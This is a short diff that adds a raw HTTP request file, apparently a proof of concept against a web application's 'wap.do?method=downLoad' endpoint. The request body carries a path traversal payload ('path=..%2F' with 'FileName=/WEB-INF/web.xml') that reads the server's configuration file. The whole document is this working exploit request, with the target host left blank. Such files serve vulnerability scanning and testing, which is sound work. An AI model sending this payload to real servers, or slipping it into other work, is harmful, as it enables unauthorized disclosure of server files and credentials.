@@ -1,0 +1,7 @@
+POST /jsoa/wap.do?method=downLoad HTTP/1.1
+Host: 
+Accept: */*
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (iPad; CPU iPad OS 14_2 like Mac OS X) AppleWebKit/536.0 (KHTML, like Gecko) FxiOS/17.4o2500.0 Mobile/82F555 Safari/536.0
+
+path=..%2F&name=&FileName=%2FWEB-INF%2Fweb.xml
